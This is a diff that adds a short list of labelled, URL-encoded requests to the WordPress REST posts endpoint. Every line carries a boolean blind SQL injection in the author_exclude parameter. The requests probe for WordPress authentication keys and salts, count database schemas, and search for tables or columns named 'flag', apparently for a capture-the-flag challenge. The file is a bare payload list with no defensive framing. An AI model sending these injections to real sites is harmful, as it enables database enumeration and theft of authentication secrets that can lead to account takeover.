@@ -1,0 +1,7 @@
+ak	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_name%3D0x617574685f6b6579)%3E0--%20-
+lsk	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_name%3D0x6c6f676765645f696e5f6b6579)%3E0--%20-
+sch	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.schemata)%3E2--%20-
+sch3	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.schemata)%3E3--%20-
+keycnt	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_name%20LIKE%20'%25key%25'%20OR%20option_name%20LIKE%20'%25salt%25'%20OR%20option_name%20LIKE%20'%25secret%25')%3E0--%20-
+flagcol	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.columns%20WHERE%20column_name%20LIKE%20'%25flag%25')%3E0--%20-
+flagtab	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.tables%20WHERE%20table_name%20LIKE%20'%25flag%25')%3E0--%20-
